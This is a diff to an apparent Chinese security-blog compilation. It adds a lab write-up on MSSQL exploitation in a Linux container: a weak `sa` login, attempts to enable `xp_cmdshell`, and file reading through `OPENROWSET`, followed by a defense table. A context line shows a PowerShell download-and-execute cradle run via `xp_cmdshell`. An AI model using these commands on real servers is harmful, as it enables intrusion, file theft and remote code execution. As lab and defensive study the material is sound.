@@ -5743,7 +5743,7 @@ IIS 的**详细错误页**会把物理路径、模块名、甚至 SQL 连接串�
 - URL: https://www.souljian.cn/p/mssql-xp-cmdshell-exploitation/
 - 分类: 数据库
 - 标签: MSSQL、SQL Server、xp_cmdshell、数据库安全
-- 发布: 2026-11-28 / 更新: 2026-11-28
+- 发布: 2026-11-28 / 更新: 2026-12-04
 - 摘要: SQL Server 的常见入口、xp_cmdshell 的开启前提与四步利用、以及为什么多数时候卡在权限上。1433 直接暴露在公网的情况现在少了，但内网里非常多，而且默认实例 + 弱口令的组合仍是最高频的成功路径。
 
 
@@ -5810,6 +5810,135 @@ EXEC xp_cmdshell 'powershell -c "IEX (New-Object Net.WebClient).DownloadString('
 
 延伸阅读：[数据库提权：MySQL、SQL Server 的四条路与前提](https://www.souljian.cn/p/database-privilege-escalation-mysql-mssql/) · [SQL 注入原理](https://www.souljian.cn/p/sql-injection-types-defense/) · [Redis 主从复制 RCE](https://www.souljian.cn/p/redis-master-slave-replication-rce/)
 
+## 实测：Linux 容器里的 SQL Server 根本没有 `xp_cmdshell`
+
+**靶标：`mcr.microsoft.com/mssql/server:2019-latest`，映射 `1433`，用 `sa` 弱口令登录。**
+
+### 一、先确认登录成功（弱口令这一步是真的）
+
+```text
+$ docker exec mssql-lab sqlcmd -S localhost -U sa -P 'Lab#Pass2026' -C -Q "SELECT @@VERSION"
+Microsoft SQL Server 2019 (RTM-CU32-GDR) (KB5132745) - 15.0.4510.2 (X64)
+    Oct 21 2026 13:34:09
+```
+
+**`sa` 登录成功，版本 15.0.4510.2。**
+
+### 二、直接调 `xp_cmdshell`：被安全配置挡住
+
+```text
+$ EXEC xp_cmdshell 'whoami'
+Msg 15281, Level 16, State 1, Procedure xp_cmdshell, Line 1
+SQL Server blocked access to procedure 'sys.xp_cmdshell' of component 'xp_cmdshell'
+because this component is turned off as part of the security configuration for this server.
+A system administrator can enable the use of 'xp_cmdshell' by using sp_configure.
+```
+
+**`15281` 的含义是"组件被关了，但可以开"——这是大家熟悉的那个状态。**
+
+### 三、按标准三步开：**开不了**
+
+```text
+$ EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+Configuration option 'show advanced options' changed from 0 to 1.
+
+$ EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+Msg 15392, Level 16, State 2, Procedure sp_configure, Line 166
+The specified option 'xp_cmdshell' is not supported by this edition of SQL Server
+and cannot be changed using sp_configure.
+
+$ SELECT name, value_in_use FROM sys.configurations WHERE name='xp_cmdshell'
+xp_cmdshell   0
+```
+
+**`15392` 是另一回事：不是"关着"，是"这个版本/平台没有这个选项"。**
+
+| 错误码 | 含义 | 还能不能救 |
+|---|---|---|
+| **15281** | 组件存在，但被关闭 | ✅ `sp_configure` 打开即可 |
+| **15392** | **这个版本/平台不支持该选项** | ❌ 改配置没用，必须换环境 |
+
+**这是本篇最重要的一条判据**：**看到 `15392` 就不要再试 `sp_configure` 了。**
+
+### 四、为什么 Linux 版没有：它是 Windows 的扩展存储过程
+
+```text
+$ SELECT CAST(SERVERPROPERTY('Edition') AS varchar(60))
+Developer Edition (64-bit)
+```
+
+**`Developer Edition` 在 Windows 上是有 `xp_cmdshell` 的，但这个实例跑在 Linux 容器里。**
+
+**`xp_cmdshell` 依赖 Windows 的进程创建与 `cmd.exe`，Linux 版 SQL Server 不实现它**——**所以"从弱口令到 `xp_cmdshell` getshell"这条链，在 Linux 环境下从第二步就断了。**
+
+**同类还有：**
+
+```text
+$ EXEC sp_configure 'Ole Automation Procedures', 1
+Msg 15392 ... 'Ole Automation Procedures' is not supported by this edition of SQL Server
+```
+
+**`sp_OACreate`（另一条常用的 COM 执行链）同样没有。**
+
+### 五、那 Linux 版还能做什么：`OPENROWSET` 读文件
+
+**`Ad Hoc Distributed Queries` 是支持的：**
+
+```text
+$ EXEC sp_configure 'Ad Hoc Distributed Queries', 1
+Configuration option 'Ad Hoc Distributed Queries' changed from 0 to 1.
+
+$ RECONFIGURE
+$ SELECT * FROM OPENROWSET(BULK '/etc/hostname', SINGLE_CLOB) AS f
+22d0073abd05
+```
+
+**读出来了——容器主机名。**
+
+**判据：`OPENROWSET(BULK ...)` 能读任意 `mssql` 用户可读的文件。** 这条在 Windows 上也成立（`C:\Windows\win.ini`），是"文件读取"这一层的能力，不是 RCE。
+
+### 六、写文件能落在哪
+
+```text
+$ SELECT SERVERPROPERTY('InstanceDefaultDataPath')
+/var/opt/mssql/data/
+```
+
+**`BACKUP DATABASE ... TO DISK = '/var/opt/mssql/data/x.bak'` 可以往这个目录写**——**但写出来的是备份文件格式，不是可执行文件**，**Linux 上也没有"写进 Web 目录就变成 shell"这条路**（除非同机跑了 PHP 且能解析任意后缀）。
+
+### 七、所以这条链在两种平台上的完整形态
+
+| 步骤 | Windows 实例 | Linux 容器（本次） |
+|---|---|---|
+| 1. 弱口令 `sa` | ✅ | ✅ 登录成功 |
+| 2. `xp_cmdshell` 开 | ✅ `sp_configure` | ❌ `15392` 不存在 |
+| 3. `sp_OACreate` | ✅ | ❌ `15392` 不存在 |
+| 4. `OPENROWSET` 读文件 | ✅ | ✅ 读到 `/etc/hostname` |
+| 5. `xp_dirtree` 打 SMB 抓 hash | ✅ | ❌ Windows API |
+| 6. `BACKUP` 写文件 | ✅ | ✅ 只能写数据目录 |
+
+**结论：Linux 版 MSSQL 被拿到 `sa` 之后，能读文件、能写备份，但拿不到命令执行。** 这不是配置问题，是平台不提供。
+
+### 八、判据汇总
+
+| 观察 | 结论 |
+|---|---|
+| `SELECT @@VERSION` 出现 "Linux" 或跑在容器里 | **先假设没有 `xp_cmdshell`** |
+| `Msg 15281` | 组件关着，可开 |
+| **`Msg 15392`** | **该版本/平台不支持，别再试** |
+| `OPENROWSET(BULK ...)` 有输出 | 文件读取成立 |
+| `sp_configure 'Ad Hoc Distributed Queries'` 成功 | Linux 版仍支持这条 |
+
+### 九、防御
+
+| 措施 | 说明 |
+|---|---|
+| **`sa` 强口令 / 禁用** | 本条链的起点 |
+| **不开 `Ad Hoc Distributed Queries`** | 默认关，别为"临时导数据"打开 |
+| **1433 不对公网** | 弱口令爆破的第一入口 |
+| **最小权限账号** | 应用账号不给 `sysadmin` |
+
+**第二条最容易发生**：**`OPENROWSET` 是运维常用的"导数据"手段，一旦按需打开就忘了关——它同时也是"读服务器任意文件"的手段。**
 
 ---
 ## Nginx 配置安全：alias 穿越、CRLF 与解析错位
